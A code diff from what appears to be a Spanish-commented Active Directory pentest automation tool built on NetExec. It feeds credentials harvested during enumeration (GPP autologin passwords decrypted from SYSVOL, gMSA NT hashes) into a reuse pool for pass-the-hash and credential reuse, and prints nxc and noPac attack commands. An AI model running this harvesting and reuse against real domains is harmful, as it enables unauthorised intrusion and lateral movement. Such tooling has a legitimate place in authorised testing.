@@ -17044,7 +17044,7 @@ def _parse_adidnsdump_csv(text):
     return rows
 
 
-def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, _scope, A, shown_auth, mask):
+def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, _scope, A, shown_auth, mask, pool=None):
     """Fase 5d/SMB — ver _creds_enum. Extraído como split mecánico (mismo cuerpo, sin cambio de comportamiento); scope/A/shown_auth/mask vienen ya calculados por el llamador."""
     rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["--shares"], timeout=120, quiet=True)
     _step(res, f"{nxc} smb {ip} {shown_auth} --shares", _nxc_ok(out), mask(out),
@@ -17151,6 +17151,13 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
                 _attach_cmd(res, _sysvol_f, [
                     f"{nxc} smb {ip} {shown_auth} -M {mod} | grep -iE 'username|password|Found'"
                     "   # lee la credencial YA descifrada de SYSVOL (clave AES pública MS14-025) y reutilízala en otros servicios"])
+                # gpp_autologin SÍ tiene parser estructurado (_parse_gpp_autologin, ya usado en
+                # _dump_creds_batch1 tras Pwn3d!) — se reutiliza aquí para alimentar el pool de
+                # reutilización en vez de dejar la credencial solo en texto libre del paso.
+                if mod == "gpp_autologin" and pool is not None:
+                    _gppa = _parse_gpp_autologin(out)
+                    for _gu, _gp in zip(_gppa["usernames"], _gppa["passwords"], strict=False):
+                        _pool_add(pool, _gu, _gp, False)
         # gpp_privileges (módulo SMB, on_login): lista los privilegios que asignan los GPO
         # (GptTmpl.inf de SYSVOL, '[Privilege Rights]') con los SIDs resueltos. SOLO LECTURA.
         # Formato real (nxc/modules/gpp_privileges.py): '[+] Privileges extracted from <ruta>:'
@@ -17186,7 +17193,7 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
                 "administrator -use-ldap   # explota noPac (confirmado arriba) — paso MANUAL")
 
 
-def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask, ldap_pw=None):
+def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask, ldap_pw=None, pool=None):
     """Fase 5d/LDAP — ver _creds_enum. Extraído como split mecánico (mismo cuerpo, sin cambio de comportamiento); con mucho el bloque más grande de _creds_enum (delegación, AS-REP/Kerberoasting, AD CS, grupos privilegiados, BloodHound/ldeep...)."""
     maq_f = None   # se rellena más abajo solo si is_dc (MachineAccountQuota es por dominio,
                     # no por host) — queda en None si no, para el cruce con ESC1 de más abajo
@@ -18066,6 +18073,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         _gmsa_f = (f"LDAP (cred {u}): gMSA legible — «{_gacct}» → hash NT {_gnt} "
                    f"(pass-the-hash directo, sin crackear)")
         res["findings"].append(("critica", _gmsa_f))
+        # El managed password de una gMSA es una credencial de DOMINIO (no local de una máquina
+        # concreta, a diferencia de LAPS) — vale contra cualquier host del mismo dominio, así que
+        # SÍ puede alimentar el pool de reutilización (_reuse_chain la reprueba contra este host).
+        if pool is not None:
+            _pool_add(pool, _gacct, _gnt, True)
         # La cuenta acaba en '$' (gMSA = cuenta de máquina/servicio): evil-winrm casi siempre
         # falla ahí (no suelen tener WinRM), así que el paso honesto es pass-the-hash con nxc
         # smb para ver DÓNDE es admin. Si manda '-d DOMINIO' (es cuenta de dominio, no local).
@@ -18848,7 +18860,7 @@ def _creds_enum_fix_certipy_bin(res):
 
 
 def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, dp, base, seen=None, domain=None,
-                 use_krb=False, dc_host=None):
+                 use_krb=False, dc_host=None, pool=None):
     """Fase 5d — enumeración de SOLO LECTURA por SMB/LDAP USANDO la credencial aportada que
     ACABA de validar (no null/guest): es justo lo que el operador espera al dar -u/-p/-H, y
     lo que faltaba (antes la credencial solo se probaba como login y la enum iba como sesión
@@ -18935,11 +18947,11 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
     try:
         if np == "smb":
             _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen,
-                            domain, use_krb, base, _scope, A, shown_auth, mask)
+                            domain, use_krb, base, _scope, A, shown_auth, mask, pool=pool)
         elif np == "ldap":
             _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen,
                              domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask,
-                             ldap_pw=ldap_pw_file.name if ldap_pw_file else None)
+                             ldap_pw=ldap_pw_file.name if ldap_pw_file else None, pool=pool)
         _creds_enum_fix_certipy_conn(res)
         _creds_enum_fix_certipy_bin(res)
     finally:
@@ -19712,7 +19724,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                 if np in ("smb", "ldap") and np not in enriched:
                     enriched.add(np)
                     _creds_enum(res, nxc, np, ip, u, secret, ch, local_auth, is_dc, port, dp, base, ad_seen, domain,
-                                use_krb=use_krb, dc_host=dc_host)
+                                use_krb=use_krb, dc_host=dc_host, pool=cred_pool)
         if not progressed:
             break
 
@@ -19943,7 +19955,8 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 # enumeración nueva. 1 vez por protocolo (enriched compartido con el bucle de abajo).
                 if np in ("smb", "ldap") and np not in enriched and hit["user"] and hit["password"]:
                     enriched.add(np)
-                    _creds_enum(res, nxc, np, ip, hit["user"], hit["password"], is_hash, local_auth, is_dc, port, dp, base, ad_seen, domain)
+                    _creds_enum(res, nxc, np, ip, hit["user"], hit["password"], is_hash, local_auth, is_dc, port, dp, base, ad_seen, domain,
+                                pool=cred_pool)
                 elif np == "mssql" and np not in enriched and hit["user"] and hit["password"]:
                     # mysql/postgres no llegan aquí (mysql/postgres hacen 'continue' antes de este
                     # bucle de bulk — no son protocolos de nxc, ver _db_cred_test más arriba).
@@ -20135,7 +20148,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
             if (ok or pwn) and np in ("smb", "ldap") and np not in enriched:
                 enriched.add(np)
                 _creds_enum(res, nxc, np, ip, u, p, is_hash, local_auth, is_dc, port, dp, base, ad_seen, domain,
-                            use_krb=use_krb, dc_host=dc_host)
+                            use_krb=use_krb, dc_host=dc_host, pool=cred_pool)
             elif (ok or pwn) and np == "mssql" and np not in enriched:   # mysql/postgres: ver _db_cred_test arriba
                 enriched.add(np)   # BD: lista bases/tablas no de sistema (+ impersonación/linked/sysadmin en MSSQL)
                 _db_enum(res, np, ip, port, u, p, base, is_hash=is_hash)
